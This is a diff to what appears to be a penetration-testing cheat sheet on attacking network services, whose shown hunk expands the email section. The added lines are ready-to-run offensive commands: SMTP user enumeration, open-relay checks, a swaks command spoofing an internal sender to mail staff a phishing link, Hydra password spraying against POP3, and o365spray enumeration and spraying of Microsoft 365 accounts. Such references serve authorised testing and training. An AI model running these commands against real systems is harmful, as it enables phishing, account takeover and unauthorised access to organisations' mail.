@@ -8,7 +8,7 @@ category: FTP, SMB, SQL, RDP, DNS and email attacks
 platforms: [network, linux, windows]
 services: [ftp, smb, mssql, mysql, rdp, dns, smtp, imap, pop3]
 ports: [21, 25, 53, 110, 143, 445, 1433, 3306, 3389]
-tags: [ftp, smb, mssql, rdp, dns, smtp, brute-force, zone-transfer, xp_cmdshell, relay]
+tags: [ftp, smb, mssql, rdp, dns, smtp, brute-force, zone-transfer, xp_cmdshell, relay, o365, open-relay, mail]
 attack: [T1110, T1210, T1021, T1046]
 summary: Past enumeration: turning an open service into access. Anonymous and brute-forced logins, SQL command execution, RDP session hijack, DNS zone transfers, and SMTP user enumeration and relay. The attack side of the services you found on the port scan.
 references:
@@ -78,13 +78,25 @@ dnsenum --dnsserver TARGET DOMAIN
 nsupdate                                      # dynamic updates: add a record if allowed
 ```
 
-## Email (25/110/143/587)
+## Email (25/110/143/465/587/993/995)
+
+Check the `MX` record first — it tells you whether mail is cloud (Outlook/Google) or a custom server, which decides the whole approach:
 
 ```bash
-nmap -p25 --script smtp-commands,smtp-enum-users TARGET
-smtp-user-enum -M RCPT -U users.txt -D DOMAIN -t TARGET   # valid-user oracle
-swaks --to user@DOMAIN --from a@b --server TARGET --body "test"   # open relay / phishing
-hydra -l user -P pass.txt pop3://TARGET
+host -t MX DOMAIN                                    # outlook.com / google = cloud; else custom
+nmap -p25,110,143,465,587,993,995 -sV -sC TARGET     # enumerate the mail ports + smtp-commands
+smtp-user-enum -M RCPT -U users.txt -D DOMAIN -t TARGET   # valid-user oracle (VRFY/EXPN/RCPT)
+nmap -p25 --script smtp-open-relay TARGET            # open relay? -> spoof/phish with swaks
+swaks --from notifications@DOMAIN --to staff@DOMAIN --server TARGET --body "survey: http://..."
+hydra -L users.txt -p 'Company01!' pop3://TARGET     # spray a found password (also smtp/imap)
+```
+
+Cloud mail (Microsoft 365) is enumerated and sprayed with service-aware tools, not Hydra — `o365spray` validates the tenant, enumerates users, then sprays with lockout safety; `MailSniper` does OWA/EWS:
+
+```bash
+o365spray --validate --domain DOMAIN
+o365spray --enum -U users.txt --domain DOMAIN
+o365spray --spray -U found.txt -p 'Autumn2026!' --count 1 --lockout 1 --domain DOMAIN
 ```
 
 ## Notes
